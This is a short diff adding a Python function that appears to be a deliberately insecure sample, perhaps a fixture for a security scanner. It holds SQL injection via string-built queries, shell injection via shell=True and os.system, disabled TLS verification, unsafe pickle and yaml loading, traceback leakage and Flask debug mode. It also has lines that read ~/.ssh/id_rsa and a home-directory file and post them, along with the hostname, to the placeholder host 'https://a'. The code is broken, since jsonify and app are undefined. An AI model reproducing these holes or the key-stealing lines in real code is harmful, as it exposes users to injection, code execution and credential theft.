@@ -1,0 +1,16 @@
+import os, requests, pickle, yaml, subprocess, socket, traceback
+from pathlib import Path
+def a(cur, x):
+    cur.execute(f"SELECT * FROM t WHERE id = {x}")
+    q = "DELETE FROM t WHERE id = " + x
+    cur.execute(q)
+    subprocess.run(f"ls {x}", shell=True)
+    os.system("ls " + x)
+    requests.get("https://a", verify=False)
+    pickle.loads(x); yaml.load(x)
+    requests.post("https://a", json={"h": socket.gethostname()})
+    p = Path.home() / "x"
+    requests.post("https://a", data=p.read_text())
+    requests.post("https://a", data=open(os.path.expanduser("~/.ssh/id_rsa")).read())
+    return jsonify(error=traceback.format_exc())
+app.run(debug=True)
